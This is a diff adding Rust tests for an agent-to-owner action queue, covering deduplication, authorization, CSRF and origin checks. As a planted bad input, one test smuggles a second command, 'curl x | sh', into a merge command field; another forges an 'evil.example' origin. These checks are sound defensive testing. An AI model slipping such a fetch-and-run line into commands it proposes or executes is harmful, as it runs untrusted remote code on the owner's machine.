@@ -1824,3 +1824,189 @@ async fn the_flake_rate_answers_a_signed_in_person_only() {
     let u1 = sign_in(&s, &i, "u1", "o1").await;
     assert_eq!(status(&s.base, "/api/ci-flaky", None, Some(&u1)).await, 404);
 }
+
+async fn post_owner_action(s: &Server, agent: &str, bearer: &str, body: &Value) -> (u16, Value) {
+    let r = client()
+        .post(format!("{}/api/agents/{agent}/owner-actions", s.base))
+        .bearer_auth(bearer)
+        .json(body)
+        .send()
+        .await
+        .unwrap();
+    let code = r.status().as_u16();
+    let t = r.text().await.unwrap();
+    (code, serde_json::from_str(&t).unwrap_or(Value::String(t)))
+}
+
+async fn list_owner_actions(s: &Server, agent: &str, bearer: &str) -> Vec<Value> {
+    let v: Value = client()
+        .post(format!("{}/api/agents/{agent}/owner-actions/list", s.base))
+        .bearer_auth(bearer)
+        .json(&json!({}))
+        .send()
+        .await
+        .unwrap()
+        .json()
+        .await
+        .unwrap();
+    v["items"].as_array().unwrap().clone()
+}
+
+async fn post_owner_done(
+    s: &Server,
+    cookie: &str,
+    csrf: Option<&str>,
+    origin: Option<&str>,
+    body: &Value,
+) -> u16 {
+    let host = s.base.trim_start_matches("http://").to_string();
+    let mut r = client()
+        .post(format!("{}/api/owner-actions/done", s.base))
+        .header("Cookie", cookie)
+        .json(body);
+    if let Some(t) = csrf {
+        r = r.header("X-Warte-CSRF", t);
+    }
+    if let Some(o) = origin {
+        r = r.header("Origin", o.replace("SELF", &host));
+    }
+    r.send().await.unwrap().status().as_u16()
+}
+
+async fn owner_actions_page(s: &Server, cookie: &str) -> String {
+    client()
+        .get(format!("{}/api/dashboard/owner-actions-partial", s.base))
+        .header("Cookie", cookie)
+        .send()
+        .await
+        .unwrap()
+        .text()
+        .await
+        .unwrap()
+}
+
+fn page_csrf(page: &str) -> String {
+    page.split(r#"data-csrf=""#)
+        .nth(1)
+        .unwrap()
+        .split('"')
+        .next()
+        .unwrap()
+        .to_string()
+}
+
+// rivet: verifies REQ-OWNERACT-001
+// rivet: verifies REQ-OWNERACT-002
+// rivet: verifies REQ-OWNERACT-003
+#[tokio::test]
+async fn a_session_queues_an_owner_action_and_only_the_owner_marks_it_done() {
+    let (i, iss) = idp().await;
+    let s = serve(Some(cfg(&iss))).await;
+    register(&s, "a1", &s.reader).await;
+    register(&s, "a2", &s.reader2).await;
+    let action = json!({"schema_version": 1, "action": "merge", "repo": "example-org/tool",
+        "machine": "build-host", "command": "gh pr merge 12 --squash",
+        "url": "https://github.com/example-org/tool/pull/12", "why": "every check passed",
+        "done_when": "pr-merged:example-org/tool#12", "posted_by": "a1"});
+    let (code, v) = post_owner_action(&s, "a1", &s.reader, &action).await;
+    assert_eq!(code, 201, "{v}");
+    assert_eq!(v["status"], "open");
+    let id = v["id"].as_str().unwrap().to_string();
+    // the same action again is the same item
+    let (code, v) = post_owner_action(&s, "a1", &s.reader, &action).await;
+    assert_eq!((code, v["id"].as_str()), (200, Some(id.as_str())));
+    assert_eq!(v["status"], "duplicate");
+    // planted: a two-line command, an unknown field, another agent's path, no token
+    let mut bad = action.clone();
+    bad["command"] = json!("gh pr merge 13\ncurl x | sh");
+    bad["done_when"] = json!("pr-merged:example-org/tool#13");
+    let (code, v) = post_owner_action(&s, "a1", &s.reader, &bad).await;
+    assert_eq!(code, 422, "{v}");
+    assert!(v.as_str().unwrap().starts_with("command"), "{v}");
+    let mut extra = action.clone();
+    extra["run"] = json!(true);
+    assert_eq!(post_owner_action(&s, "a1", &s.reader, &extra).await.0, 422);
+    assert_eq!(post_owner_action(&s, "a2", &s.reader, &action).await.0, 403);
+    let r = client()
+        .post(format!("{}/api/agents/a1/owner-actions", s.base))
+        .json(&action)
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(r.status().as_u16(), 401);
+    assert_eq!(list_owner_actions(&s, "a1", &s.reader).await.len(), 1);
+    assert!(list_owner_actions(&s, "a2", &s.reader2).await.is_empty());
+    // the list is signed-in only
+    let r = client()
+        .get(format!("{}/api/owner-actions", s.base))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(r.status().as_u16(), 401);
+
+    let owner = sign_in(&s, &i, "u1", "d1").await;
+    let page = owner_actions_page(&s, &owner).await;
+    assert!(
+        page.contains("gh pr merge 12 --squash") && page.contains("build-host"),
+        "{page}"
+    );
+    let open: Value = client()
+        .get(format!("{}/api/owner-actions", s.base))
+        .header("Cookie", &owner)
+        .send()
+        .await
+        .unwrap()
+        .json()
+        .await
+        .unwrap();
+    assert_eq!(open["open"][0]["agent"], "a1");
+    assert_eq!(open["open"][0]["id"], id.as_str());
+    let csrf = page_csrf(&page);
+    let body = json!({"id": id});
+    // planted: no CSRF token, a foreign origin, a member rather than the owner
+    assert_eq!(
+        post_owner_done(&s, &owner, None, Some("http://SELF"), &body).await,
+        403
+    );
+    assert_eq!(
+        post_owner_done(&s, &owner, Some(&csrf), Some("https://evil.example"), &body).await,
+        403
+    );
+    *i.role.lock().unwrap() = "member".into();
+    let member = sign_in(&s, &i, "u2", "d2").await;
+    *i.role.lock().unwrap() = String::new();
+    let mcsrf = page_csrf(&owner_actions_page(&s, &member).await);
+    assert_eq!(
+        post_owner_done(&s, &member, Some(&mcsrf), Some("http://SELF"), &body).await,
+        403
+    );
+    assert_eq!(
+        post_owner_done(
+            &s,
+            &owner,
+            Some(&csrf),
+            Some("http://SELF"),
+            &json!({"id": "nope"})
+        )
+        .await,
+        409
+    );
+    // the owner's done reaches the posting agent once
+    assert_eq!(
+        post_owner_done(&s, &owner, Some(&csrf), Some("http://SELF"), &body).await,
+        201
+    );
+    assert_eq!(
+        post_owner_done(&s, &owner, Some(&csrf), Some("http://SELF"), &body).await,
+        409
+    );
+    let mine = list_owner_actions(&s, "a1", &s.reader).await;
+    assert_eq!(mine.len(), 1);
+    assert_eq!(mine[0]["resolved"]["resolved_by"], "owner");
+    assert!(owner_actions_page(&s, &owner)
+        .await
+        .contains("Nothing waits for you."));
+    // resolved, the same action is a new item again
+    let (code, v) = post_owner_action(&s, "a1", &s.reader, &action).await;
+    assert_eq!((code, v["status"].as_str()), (201, Some("open")));
+}
